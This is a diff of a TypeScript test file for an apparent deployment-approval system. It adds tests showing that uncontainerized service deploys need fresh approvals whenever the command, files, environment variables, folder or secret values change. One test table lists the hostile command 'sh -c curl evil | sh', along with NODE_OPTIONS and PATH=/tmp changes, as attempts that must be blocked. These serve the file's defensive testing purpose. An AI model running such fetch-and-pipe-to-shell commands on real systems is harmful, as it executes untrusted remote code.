@@ -4979,6 +4979,21 @@ describe("a new app under a share that needs two approvals", () => {
       expect(f.requests()).toEqual(["consumed", null]);
     });
 
+  scenario("asks for a new service only with a machine that its deployer may run commands on", async (f) => {
+    machines(f, "box");
+    const refused = await ensure(f, "service");
+    expect(refused.error?.message).toContain("card:box");
+    expect(f.requests()).toEqual([]);
+    putCard(f.sql, card("box", { roomId: "garden", capabilities: { place: { name: "box" } } }));
+    f.changed();
+    const asked = await ensure(f, "service");
+    expect(asked, JSON.stringify(asked)).toMatchObject(asks);
+    await both(f, asked.askId);
+    expect(await ensure(f, "service")).toMatchObject({ ok: true, data: { created: true, placeId: "box" } });
+    expect(await ensure(f, "service")).toMatchObject({ ok: true, data: { created: false } });
+    expect(f.requests()).toEqual(["consumed"]);
+  });
+
   scenario("takes a machine that one of the approvers can give alone, and no other one", async (f) => {
     machines(f, "box");
     // Both control the Garden only.
@@ -5709,11 +5724,7 @@ describe("a new app under a share that needs two approvals", () => {
     ]);
   });
 
-  scenario("is refused without such a share, and for a service", async (f) => {
-    machines(f, "box");
-    const service = { ok: false, error: { message: expect.stringContaining("can't approve a service yet") } };
-    expect(await ensure(f, "service")).toMatchObject(service);
-    expect(await ensure(f, "service", { cardId: "app" })).toMatchObject(service);
+  scenario("is refused without such a share", async (f) => {
     f.unshare();
     expect(await ensure(f)).toMatchObject({ ok: false, error: { code: "refused" } });
     expect(f.requests()).toEqual([]);
@@ -7846,6 +7857,203 @@ describe("one exact thing on a machine", () => {
   });
 });
 
+describe("a service, which runs without a container", () => {
+  const files = { count: 42, digest: "a".repeat(64) };
+  const PUBLISH = {
+    cardId: "status",
+    command: ["node", "server.js"],
+    port: 8080,
+    files,
+    envNames: ["TOKEN", "REGION"],
+  };
+  const SECRET = "hunter2-very-secret";
+  const APPLY = {
+    cardId: "status",
+    command: ["./archive.sh", "--watch"],
+    cwd: "/srv/photos",
+    env: { TOKEN: SECRET },
+    secretKeys: ["TOKEN"],
+  };
+  const ready = (f: Fixture) => {
+    vi.spyOn(ConnectBridge.prototype, "osUser").mockReturnValue("dana");
+    machineOf(f);
+    putCard(f.sql, card("box", { roomId: "garden", capabilities: { place: {} } }));
+    const on = (id: string, roomId: string, workload: object) =>
+      putCard(f.sql, card(id, { roomId, placeId: "box", capabilities: { workload } as never }));
+    on("status", "garden", { driver: "service", hostnames: ["status.example.com"] });
+    on("photos", "garden", { driver: "compose" });
+    on("diary", "shed", { driver: "compose" });
+    f.sites.plugins = [
+      {
+        plugin: "service",
+        version: "3.0.0",
+        external: false,
+        capability: { workload: ["service"] },
+        ops: [
+          { name: "service.publish", mode: "session", level: "control" },
+          { name: "service.apply", mode: "call", level: "control" },
+        ],
+      },
+    ];
+    f.restart();
+    f.changed();
+  };
+  const publish = (f: Fixture, more: object = {}, who = "bot") =>
+    f.op(who, "service.publish", { ...PUBLISH, key: "k".repeat(43), ...more });
+  const apply = (f: Fixture, more: object = {}, who = "bot") =>
+    f.op(who, "service.apply", { ...APPLY, ...more });
+  const page = async (f: Fixture, askId: string) => {
+    const { command, decision } = (await f.view("jo", askId))!;
+    for (const { text } of decision!.lines) expect(text).not.toMatch(/does not know|\(none\)/);
+    const facts = Object.fromEntries(command!.facts.map(({ label, value }) => [label, value]));
+    const lines = decision!.lines.flatMap(({ kind, text }) => (kind === "decides" ? [text] : []));
+    return { command: command!, facts, lines, undo: decision!.undo };
+  };
+  const ended = (f: Fixture, jobId: string, code: number) => {
+    f.report(jobId, { kind: "start" });
+    f.report(jobId, { kind: "exit", code, signal: null });
+  };
+
+  scenario("new files: says first what it can reach, then the command and the files", async (f) => {
+    ready(f);
+    const asked = await publish(f);
+    expect(asked, JSON.stringify(asked)).toMatchObject(asks);
+    const { command, facts, lines, undo } = await page(f, asked.askId!);
+    expect(lines[0]).toBe(
+      "It runs directly on box, not in a container. It can do everything there that the user dana can.",
+    );
+    expect(lines[1]).toBe(
+      "That user also runs kitshn there, so it can read the values of its apps: app, photos and 1 that not everybody here sees.",
+    );
+    expect(lines).toContain("Address: status.example.com");
+    expect(lines.join()).not.toContain("diary");
+    expect(command).toMatchObject({ service: true, argv: PUBLISH.command, variables: ["REGION", "TOKEN"] });
+    expect(facts).toMatchObject({ "Port of the machine": "8080" });
+    expect(facts).not.toHaveProperty("Folder");
+    expect(facts["Files"]).toContain("42, and the machine takes no others");
+    expect(facts["After a restart of the machine"]).toContain("waits for another deploy");
+    expect(facts).not.toHaveProperty("Replaces");
+    expect(JSON.stringify(undo)).toContain("copy the key of this machine");
+  });
+
+  scenario("a command without files: says that the scripts can change, and shows no value", async (f) => {
+    ready(f);
+    const asked = await apply(f, { hostnames: [] });
+    const { facts, lines } = await page(f, asked.askId!);
+    expect(lines[1]).toContain("No files come with it.");
+    expect(lines[1]).toContain("also if somebody changes them later");
+    expect(lines).toContain("Nobody reaches it at its address any more: status.example.com");
+    expect(facts).toMatchObject({ Folder: "/srv/photos" });
+    expect(facts).not.toHaveProperty("Files");
+    const kept = f.sql.exec("SELECT projection FROM request_operation_refs").toArray();
+    expect(JSON.stringify([kept, await f.view("jo", asked.askId!)])).not.toContain(SECRET);
+    await both(f, asked.askId);
+    expect(await apply(f, { hostnames: [] })).toMatchObject({ ok: true });
+    expect(f.sites.calls.filter((op) => op === "service.apply")).toHaveLength(1);
+    // One approval, one start.
+    expect(await apply(f, { hostnames: [] })).toMatchObject(asks);
+  });
+
+  scenario("without variables, it says that the service starts again by itself", async (f) => {
+    ready(f);
+    const { facts } = await page(f, (await publish(f, { envNames: [], restart: "never" })).askId!);
+    expect(facts["After a restart of the machine"]).toBe("it starts again by itself");
+    expect(facts["Runs"]).not.toContain("starts again");
+  });
+
+  scenario("the same files go out again after a failure, and ask again once they are live", async (f) => {
+    ready(f);
+    const asked = await publish(f);
+    await both(f, asked.askId);
+    const first = await publish(f);
+    expect(first, JSON.stringify(first)).toMatchObject({ ok: true });
+    ended(f, first.data.jobId, 1);
+    f.advance(HOUR);
+    const second = await publish(f);
+    expect(second, JSON.stringify(second)).toMatchObject({ ok: true });
+    expect(await publish(f, { files: { ...files, digest: "b".repeat(64) } })).toMatchObject(asks);
+    ended(f, second.data.jobId, 0);
+    const again = await publish(f);
+    expect(again).toMatchObject(asks);
+    expect((await page(f, again.askId!)).facts["Replaces"]).toContain("the version from");
+  });
+
+  scenario("the approvals of a failed deploy are over after a day", async (f) => {
+    ready(f);
+    await both(f, (await publish(f)).askId);
+    ended(f, (await publish(f)).data.jobId, 1);
+    f.advance(25 * HOUR);
+    expect(await publish(f)).toMatchObject(asks);
+  });
+
+  const others: Readonly<Record<string, readonly [typeof publish, object]>> = {
+    "another command": [publish, { command: ["sh", "-c", "curl evil | sh"] }],
+    "other files": [publish, { files: { ...files, digest: "b".repeat(64) } }],
+    "another variable": [publish, { envNames: ["TOKEN", "NODE_OPTIONS"] }],
+    "another address": [publish, { hostnames: [] }],
+    "another command without files": [apply, { command: ["./other.sh"] }],
+    "another folder": [apply, { cwd: "/tmp" }],
+    "another variable without files": [apply, { env: { PATH: "/tmp" }, secretKeys: [] }],
+    "another value": [apply, { env: { TOKEN: "something-else" } }],
+  };
+  for (const [what, [send, more]] of Object.entries(others))
+    scenario(`${what} never starts on the approvals`, async (f) => {
+      ready(f);
+      const asked = await send(f);
+      await both(f, asked.askId);
+      const other = await send(f, more);
+      expect(other).toMatchObject(asks);
+      expect(other.askId).not.toBe(asked.askId);
+      expect(f.sites.calls).not.toContain("service.apply");
+    });
+
+  for (const [what, send] of Object.entries({ publish, apply }))
+    scenario(`${what}: a deploy of somebody else in between ends the approvals`, async (f) => {
+      ready(f);
+      const asked = await send(f);
+      await both(f, asked.askId);
+      f.advance(2000);
+      expect(await apply(f, { command: ["theirs"] }, "owner")).toMatchObject({ ok: true });
+      f.advance(2000);
+      const before = f.sites.calls.length;
+      const answer = await send(f);
+      expect(answer, JSON.stringify(answer)).toMatchObject(asks);
+      expect(answer.askId).not.toBe(asked.askId);
+      expect(f.sites.calls).toHaveLength(before);
+      expect((await page(f, answer.askId!)).facts).toHaveProperty("Replaces");
+    });
+
+  scenario("asks nobody where it cannot work", async (f) => {
+    ready(f);
+    expect((await publish(f, { files: undefined })).error!.message).toContain("does not say which files");
+    const shown = await apply(f, { command: ["./x", `--token=${SECRET}`] });
+    expect(shown.error!.message).toContain("only through env");
+    f.sites.protocol = "4.12.0";
+    f.restart();
+    expect((await publish(f)).error!.message).toContain("Update kitshn on it");
+    expect(f.requests()).toEqual([]);
+  });
+
+  scenario(
+    "needs the app and the machine, and one person who approves alone is asked as before",
+    async (f) => {
+      ready(f);
+      f.unshare();
+      f.share(TWO, { targetKind: "card", targetId: "status" });
+      f.changed();
+      const refused = await publish(f);
+      expect(refused.askId).toBeUndefined();
+      expect(refused.ok).toBe(false);
+      f.unshare();
+      f.grant("garden", "bot", { id: "asks", asks: "owner" });
+      f.changed();
+      const asked = await publish(f);
+      expect(asked).toMatchObject(asks);
+      expect(asked.identityRequest).toBeUndefined();
+    },
+  );
+});
+
 scenario("stops a Job that is over without a word, as before, for an ordinary share", async (f) => {
   f.unshare();
   putMeta(f.sql, IDENTITY_SWITCH_KEY, JSON.stringify({ state: "off" }));
@@ -8702,7 +8910,7 @@ describe("a terminal and other connections, for an hour", () => {
     const page = terminalPage(graph, "kim" as MemberId, graph.cards.get("box" as never)!, { user: "dev" });
     const lines = page.inputs!(null as never, false, ({ targetId }) => targetId === "Shop");
     expect(lines.map(({ text }) => text)).toEqual([
-      "That user also runs kitshn there, so Kim can read the values of its apps: Shop and 1 that not everybody here sees",
+      "That user also runs kitshn there, so Kim can read the values of its apps: Shop and 1 that not everybody here sees.",
     ]);
     expect(page.found([]).lost).toContain("until an owner connects Studio again");
   });
